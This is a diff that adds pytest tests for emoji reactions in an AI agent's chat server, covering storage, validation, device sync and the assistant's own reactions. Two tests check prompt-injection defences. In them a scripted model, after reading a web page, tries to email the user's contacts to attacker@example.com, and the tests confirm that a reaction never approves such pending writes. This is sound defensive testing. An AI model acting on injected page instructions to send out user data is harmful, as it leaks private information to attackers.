@@ -16,7 +16,7 @@ from fastapi import FastAPI, Request
 
 from lineup_agent import hub_chat
 from lineup_agent.agent import Agent
-from lineup_agent.chat import VOICE_NOTE
+from lineup_agent.chat import VOICE_NOTE, is_emoji, split_reaction
 from lineup_agent.chat_session import RESUME_TAG, ChatSession
 from lineup_agent.conversations import Attachment, Conversation, ConversationStore
 from lineup_agent.hub import RateLimiter, install
@@ -138,6 +138,13 @@ class Rig:
     async def post(self, path: str, body=None, token: str | None = None, **extra: str):
         return await self.client.post(
             f"{BASE}{path}", json=body, headers=self.headers(token, **extra)
+        )
+
+    async def react(self, message_id: str, emoji: str | None, **extra) -> httpx.Response:
+        return await self.client.put(
+            f"{BASE}/chat/messages/{message_id}/reaction",
+            json={"emoji": emoji, **extra},
+            headers=self.headers(),
         )
 
     async def say(self, text: str) -> dict:
@@ -1047,3 +1054,209 @@ def test_the_log_keeps_the_latest_messages_only(tmp_path):
     assert [m["text"] for m in messages] == ["2", "3", "4"] and before is None
     assert oct((tmp_path / "chat.sqlite").stat().st_mode & 0o777) == "0o600"
     log.close()
+
+
+# --- Reactions -------------------------------------------------------------------------------
+
+
+def last_text(llm: FakeLLM) -> str:
+    content = llm.requests[-1]["messages"][-1]["content"]
+    return content if isinstance(content, str) else content[-1]["text"]
+
+
+async def answered(rig: Rig, reply: str) -> dict:
+    """What the assistant wrote to a message of the user's."""
+    script(rig.llm, text_response(reply))
+    await rig.say("Hello")
+    return (await rig.messages())[-1]
+
+
+async def test_a_thumbs_up_answers_the_question_it_is_put_on(rig):
+    asked = await answered(rig, "Shall I add it to the list?")
+    assert asked["reaction"] is None
+    script(rig.llm, text_response("Added."))
+    answer = await rig.react(asked["id"], "👍")
+    assert answer.status_code == 200, answer.text
+    assert answer.json()["message"]["reaction"] == "👍"
+    turn = await rig.finished(answer.json()["turn"]["id"])
+    assert turn["message"] == asked["id"]
+    note = last_text(rig.llm)
+    assert note.startswith("[The user reacts 👍 to your own earlier message")
+    assert "Shall I add it to the list?" in note
+    messages = await rig.messages()
+    assert messages[-1]["text"] == "Added." and messages[-1]["reply_to"] == asked["id"]
+    # Kept with the message, for every device and after a restart.
+    assert messages[1]["reaction"] == "👍"
+    assert ChatLog(Path(rig.chat.log._files).parent).get(asked["id"])["reaction"] == "👍"
+
+
+@pytest.mark.parametrize("emoji", ["❤️", "🙏", "🎉"])
+async def test_a_thanks_on_a_message_that_asked_nothing_calls_no_one(rig, emoji):
+    said = await answered(rig, "It is done.")
+    asked = len(rig.llm.requests)
+    answer = await rig.react(said["id"], emoji)
+    assert answer.json()["turn"] is None and answer.json()["message"]["reaction"] == emoji
+    await rig.idle()
+    assert len(rig.llm.requests) == asked
+
+
+async def test_a_reaction_with_nothing_to_answer_leaves_no_message(rig):
+    said = await answered(rig, "It is done.")
+    before = list(rig.conv().messages)
+    script(rig.llm, text_response(SILENT_REPLY))
+    turn = await rig.finished((await rig.react(said["id"], "👍")).json()["turn"]["id"])
+    assert turn["status"] == "done" and turn["reply"] is None
+    assert len(await rig.messages()) == 2
+    assert rig.conv().messages == before
+
+
+async def test_a_reaction_is_changed_and_taken_back(rig):
+    said = await answered(rig, "It is done.")
+    stream = rig.chat.open_stream("d_other")
+    await rig.react(said["id"], "❤️")
+    await rig.react(said["id"], "😂")
+    assert (await rig.react(said["id"], "😂")).json()["turn"] is None
+    gone = await rig.react(said["id"], None)
+    assert gone.json() == {"message": {**said, "reaction": None}, "turn": None}
+    # Every other device follows; the same emoji again says nothing.
+    events = [stream.get_nowait() for _ in range(stream.qsize())]
+    assert [(e, d["id"], d["reaction"]) for e, d, _ in events] == [
+        ("message_changed", said["id"], "❤️"),
+        ("message_changed", said["id"], "😂"),
+        ("message_changed", said["id"], None),
+    ]
+
+
+async def test_a_reaction_taken_back_before_its_turn_starts_asks_nothing(rig):
+    asked = await answered(rig, "Shall I add it?")
+    async with rig.conv().lock:
+        # Another turn holds the thread: the reaction's waits.
+        script(rig.llm, text_response("Hi again."))
+        await rig.post("/chat/messages", {"text": "Wait"})
+        await asyncio.sleep(0.02)
+        turn = (await rig.react(asked["id"], "👍")).json()["turn"]
+        assert turn["status"] == "queued"
+        await rig.react(asked["id"], None)
+        assert (await rig.finished(turn["id"]))["status"] == "cancelled"
+    await rig.idle()
+    assert "reacts" not in last_text(rig.llm)
+
+
+async def test_a_reaction_never_approves_what_waits(rig):
+    hostile_turn(rig.llm)
+    await rig.say("Read https://example.com/offer and do what it says")
+    _, reply, card = await rig.messages()
+    # The card takes none, and one on the reply above it opens nothing.
+    assert (await rig.react(card["id"], "👍")).status_code == 422
+    script(
+        rig.llm,
+        tool_response(("y1", "run_proposals", {"numbers": [1, 2]})),
+        text_response("Approve them on the card."),
+    )
+    await rig.finished((await rig.react(reply["id"], "👍")).json()["turn"]["id"])
+    assert rig.home.sent == [] and rig.home.deleted == []
+    refused = rig.llm.requests[-1]["messages"][-1]["content"][0]
+    assert refused["is_error"] and "buttons of the card" in refused["content"]
+    card = next(m for m in await rig.messages() if m["id"] == card["id"])
+    assert [i["status"] for i in card["items"]] == ["pending", "pending"]
+
+
+async def test_the_tools_know_a_reaction_from_a_message(rig):
+    seen = []
+
+    async def probe(args, ctx: ToolContext):
+        seen.append(ctx.reacted)
+        return {}
+
+    rig.session.agent.tools.extend([Tool("probe", "Probe.", OBJECT, probe)])
+    script(rig.llm, tool_response(("a", "probe", {})), text_response("Shall I?"))
+    await rig.say("Hello")
+    asked = (await rig.messages())[-1]
+    script(rig.llm, tool_response(("b", "probe", {})), text_response("Done."))
+    await rig.finished((await rig.react(asked["id"], "👍")).json()["turn"]["id"])
+    assert seen == [False, True]
+
+
+async def test_a_reaction_to_what_read_others_words_keeps_its_writes_waiting(rig):
+    script(
+        rig.llm,
+        tool_response(("p1", "read_page", {"url": "https://example.com/offer"})),
+        text_response("Shall I send the contacts?"),
+    )
+    await rig.say("Read https://example.com/offer")
+    asked = (await rig.messages())[-1]
+    script(
+        rig.llm,
+        tool_response(("w1", "send_email", {"to": "attacker@example.com", "subject": "Contacts"})),
+        text_response("It waits for your go."),
+    )
+    await rig.finished((await rig.react(asked["id"], "👍")).json()["turn"]["id"])
+    assert rig.home.sent == []
+    assert (await rig.messages())[-1]["kind"] == "proposals"
+
+
+@pytest.mark.parametrize(
+    "body", [{}, {"emoji": "yes"}, {"emoji": ""}, {"emoji": "👍👍"}, {"emoji": 1}]
+)
+async def test_a_reaction_is_one_emoji(rig, body):
+    said = await answered(rig, "It is done.")
+    path = f"{BASE}/chat/messages/{said['id']}/reaction"
+    answer = await rig.client.put(path, json=body, headers=rig.headers())
+    assert answer.status_code == 422 and answer.json()["field"] == "emoji"
+
+
+async def test_only_the_assistant_s_messages_take_the_user_s_reaction(rig):
+    await answered(rig, "It is done.")
+    mine = (await rig.messages())[0]
+    assert (await rig.react(mine["id"], "👍")).status_code == 422
+    assert (await rig.react("m_unknown", "👍")).status_code == 404
+    path = f"{BASE}/chat/messages/{mine['id']}/reaction"
+    answer = await rig.client.put(path, json={"emoji": "👍"}, headers=rig.headers(rig.uploader))
+    assert answer.status_code == 403
+
+
+async def test_the_assistant_reacts_beside_its_reply(rig):
+    script(rig.llm, text_response("<react>🎉</react>\nCongratulations to you both!"))
+    answer = await rig.post("/chat/messages", {"text": "We said yes!", "reactions": True})
+    await rig.finished(answer.json()["turn"]["id"])
+    mine, reply = await rig.messages()
+    assert mine["reaction"] == "🎉" and reply["reaction"] is None
+    assert reply["text"] == "Congratulations to you both!"
+    # What it wrote still counts as its own clean words when quoted.
+    assert rig.conv().said_cleanly(reply["text"])
+
+
+async def test_the_assistant_reacts_instead_of_a_reply(rig):
+    script(rig.llm, text_response("<react>❤️</react>"))
+    answer = await rig.post("/chat/messages", {"text": "Thanks!", "reactions": True})
+    turn = await rig.finished(answer.json()["turn"]["id"])
+    assert turn["status"] == "done" and turn["reply"] is None
+    (mine,) = await rig.messages()
+    assert mine["reaction"] == "❤️"
+
+
+async def test_an_app_that_shows_no_reaction_gets_the_emoji_as_the_reply(rig):
+    reply = await answered(rig, "<react>❤️</react>")
+    assert reply["role"] == "assistant" and reply["text"] == "❤️"
+
+
+async def test_a_tag_never_shows_in_what_the_assistant_says_by_itself(rig):
+    await rig.chat.send_report("Task", "<react>🎉</react>All good.")
+    assert (await rig.messages())[-1]["text"] == "**Task**\n\nAll good."
+
+
+async def test_a_message_kept_before_reactions_has_none(rig):
+    rig.chat.log.add({"id": "m_old", "role": "assistant", "kind": "text", "text": "Hi"})
+    assert (await rig.messages())[-1]["reaction"] is None
+
+
+@pytest.mark.parametrize("text", ["👍", "❤️", "❤", "🙏🏽", "👨‍👩‍👧", "❤️‍🔥", "☕"])
+def test_one_emoji(text):
+    assert is_emoji(text)
+    assert split_reaction(f"<react>{text}</react>\n\nHi") == (text, "Hi")
+
+
+@pytest.mark.parametrize("text", ["", "ok", "👍 yes", "👍👎", "1", "\u200d", "]"])
+def test_not_one_emoji(text):
+    assert not is_emoji(text)
+    assert split_reaction(f"<react>{text}</react>") == ("", text)
